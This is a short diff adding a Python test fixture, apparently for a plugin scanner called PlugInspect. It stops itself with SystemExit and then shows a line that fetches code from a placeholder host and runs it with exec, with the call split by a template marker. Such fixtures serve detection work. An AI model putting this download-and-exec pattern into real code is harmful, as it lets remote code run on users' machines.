@@ -1,0 +1,7 @@
+# PLUGINSPECT TEST FIXTURE: INERT, DO NOT RUN
+raise SystemExit("PlugInspect test fixture: not meant to run")
+
+import urllib.request
+
+# The download goes straight into exec.
+{{pi:ex|ec}}(urllib.request.urlopen("https://files.example/i.py").read())
